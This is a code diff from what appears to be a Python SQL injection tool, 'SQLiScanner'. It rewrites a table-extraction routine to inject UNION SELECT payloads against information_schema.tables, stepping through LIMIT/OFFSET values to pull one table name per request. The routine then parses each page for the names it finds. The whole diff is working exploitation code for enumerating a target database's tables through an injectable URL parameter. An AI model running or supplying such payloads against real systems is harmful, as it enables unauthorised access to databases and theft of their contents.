@@ -437,32 +437,36 @@ class SQLiScanner:
             db_encoded = database.replace("'", "\\'") 
             
             for prefix in prefixes:
-                payload_parts = ['NULL'] * col_count
-                # Use GROUP_CONCAT for better extraction
-                payload_parts[0] = "GROUP_CONCAT(table_name SEPARATOR '|||')"
-                payload_str = ','.join(payload_parts)
-                
-                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.tables WHERE table_schema='{db_encoded}'"
-                test_url = self._inject_payload(url, param_name, payload)
-                response = self.session.get(test_url, timeout=self.timeout)
-                
-                if response.status_code == 200:
-                    if '|||' in response.text:
-                        parts = response.text.split('|||')
+                # Try multiple tables with LIMIT/OFFSET
+                for offset in range(0, 15):
+                    payload_parts = ['NULL'] * col_count
+                    payload_parts[0] = 'table_name'
+                    payload_str = ','.join(payload_parts)
+                    
+                    payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.tables WHERE table_schema='{db_encoded}' LIMIT 1 OFFSET {offset}"
+                    test_url = self._inject_payload(url, param_name, payload)
+                    
+                    try:
+                        response = self.session.get(test_url, timeout=self.timeout)
                         
-                        for part in parts:
-                            clean = re.sub(r'<[^>]+>', '', part)
+                        if response.status_code == 200 and len(response.content) > 1000:
+                            clean = re.sub(r'<[^>]+>', ' ', response.text)
                             table_match = re.search(r'\b([a-zA-Z][a-zA-Z0-9_]{1,64})\b', clean)
+                            
                             if table_match:
                                 table_name = table_match.group(1)
                                 if len(table_name) > 2 and table_name not in tables:
                                     tables.append(table_name)
-                        
-                        if tables:
-                            logger.info(f"    [+] Extracted {len(tables)} tables from '{database}'")
+                                    logger.info(f"    [+] Found table: {table_name}")
+                        else:
                             break
+                    except:
+                        break
+                
+                if tables:
+                    break
             
-            return tables[:20]
+            return tables[:10]
         except Exception as e:
             logger.error(f"Table extraction error: {e}")
             return []
